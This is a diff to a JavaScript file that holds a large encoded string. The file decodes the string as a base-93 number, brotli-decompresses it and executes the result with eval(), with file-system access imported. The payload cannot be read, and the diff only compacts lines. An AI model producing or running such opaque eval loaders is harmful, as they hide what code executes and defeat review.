@@ -1,5 +1,4 @@
-import d from'zlib';
-import f from'fs';
+import d from'zlib';import f from'fs';
 let x=`)oC5zPK>:v%FYO=:_3R4k|1;WS1}F-%:Dacx^_qu4P_|5lB{1:pvw{7Hf;f"Y+YjJbG%~*9j}L12dZL=!<~9z9;lE?)&2X4=HfkR{sIrOvY^NC/x&F}}OC+Cq.0da]h/XY5;b8PzBH9O.Av6FB=/u!Ky$eEM(L ^,k)x7kZ+149a9]v0:Y?CSS6DLDpW%By^k3p+;(mX2^+n2VLyy3e:g{'lQ?WTREd86-TO&(oew |[CnFx9TutP@J0WNSDj_JhSqBfxF~L{8'9*7a:w-=E4"Bd[A8oROk2;5jYBS<JA*omJ)O=xS}BKm?@BiT-|IiDa+!@4T]{]L$yp>U9:'XI,'$mtUBPiBHLx9sY&M9ux@sn,OMTFKLM]b$rEWcux_@k1r+]1b;E!g,vB@}L8%wE3nopm#a=z-.v'/*'=N)0SuvgRW((tGNh13Wn1;H$lQNF5RiMkAn"s#6,IK7o0Z<wmGp/|%D}Trst(U_H>|0(6 t"kO4eF luLw4xP,#?+-i+i1Wi9moT>`;
 x+=`48SOc-B8IoI(~+:/!s%ywu1m7N^ZK'VLhbu*_2J"|V&^^r|DXKM"_J50%6.{ksmW!MQGGY{]mJI*p{'>MP CRL~0h>|"4pHrGAa7Xj1o=2JsZ_a3%m >68!Ew^fi/CqNRtqLxeIZ.^~I(aGbxwSBC)MKMAT~gK*3g[>mD@0y/gzmzboJrV$d)N}HgH2,-<VEa#B'|g_k*aa5!LDeBc[lb7,/o$0M|%jC;|a7v3?<&9ER[ Z-E0$$y(M0(f0@0wAV=%zhD4*Tpu%mH0Yk~ShkujfwMR-~vz'k"1T6SgjE$Y*Ae:d1e{_y4k6]#=ZZw_U[LII/HC~o01q}tjso4W;<jk8|F^/<4P y}qi!R#:[Y8L|'epI,2'bJ.>i!#t/=7x?.CK2n^T#e"iVJnjT;UlMxdTyT*=P*6F,&R96Cv,PFez@sjOV7AY/Xzk^#4omtd%e^t,PaD'MPFd i2>Bnu0;X(,8tN#1PFNFUs;i#84gE=)~FKHC&gEnP3hUPhiaaX(O7YcJMgL0E`;
 x+=`K"mY_9,NPb|Wf1p|7G7mOIYr$JQ/u&&Pwb_90>c"<9zn6>?I~2McbQSCAkBW}teI:5Kq"IuJJ'U<2sV!Wi]%n>u6hdpZdH|)nv7DJh4/TXPqxmbB;9,Fp4DZ(|=w=}.+C?>.SfM;P(P/tH=ZiZ{[~/>3Zn8yG/rc_CeW! }pWL=beOuX"1V]b@MiYL:/+ZA{o%O'BY1+bez;W0~[9GSh.:^Rn#!=Nj=l#Ps1lr:u$2=JWb(ccA1{jIl$.;HYrAS3g5r#DP;-+]1Qj:cC9c)~;^;::xZ?y6N$yhV_nG+nr5K7Xy#XOl@ALFc]u6!#7ZDfUeaWqtD.L,s+GK?!/p76W]BBcK;6L%yqUpw!,/Z~SU!8f}{^wM7}*l)8IFM01q>}y.9~Fe(O@ph)[bU5XRTa_LX<gSY]Nl(h{O9|rF+K_z(T}LZEF"tWE|'5?}o^,]ejsLmZHo1^a*e&%AD2f=595.7}IexrcZQo$:eli/|(|x]/]E]#A{0;#Me^o'|)Ws]e)&|';>;;8`;
@@ -8,5 +7,4 @@ x+=`FVQNJE^LiPgZZ56]pxb@e(q~X0_+"&!pFu;:3si<^KNAS#i&CS^}U>,0GBV$eehX+K^wUEO0RA*_
 x+=`u~O/LC?;x~#6d0MPv|sQ1!%Xj ~9Hv2-mW=)/klF:SWnJ<'O}Y(aQVv/Tuwb$pLD"@^vgcIvtUUrxL.k5,mbACw7uh@ePSyO,u/Uwo=xNdS,rvU0|gv$1#jV<*U=rl15BL4*NYe&zx"*bAzF-CaDib"R49@I!WN4+zE_Uv9=~%+>|j9ZTp&8jk6tY)+"c5o.z-FgWBhP:1[sM+q[8ysZsJ6Q^a2M<xh>ugl#$(7SATg{Q#z70SFq9=8M_slt'7:jV^%5a}]Gtz65.kn-j8}Y)/l;/b(U-U#pUTh'=wX{"t7yQzF'zYh&i"wq;7; X/@4znw)=GPaeTP^mlhNGt!pK$<^Z_&fFa1+JI9QF&-+s A2UGI33&vFM<|}L<IQ'#AwzHd}]26EWXwnj@mr"k)5X-I'iF^y.p|j7w_j?'"ER]0Csoi~a(BawS_zbW5~L|im4EefWrry/7oT$=*%"Ir5Le&yq$Sv2nt_1:j57z)}LJGG-1K"@_]FvDHK+DQ3&"/=eS3jv`;
 let v=0n;
 for(const c of x)v=v*93n+BigInt(c.charCodeAt()-32-(c>'\\')-(c>'`'));
-const h=v.toString(16);
-eval(''+d.brotliDecompressSync(Buffer.from(h,'hex').subarray(1)));
+eval(''+d.brotliDecompressSync(Buffer.from(v.toString(16),'hex').subarray(1)));
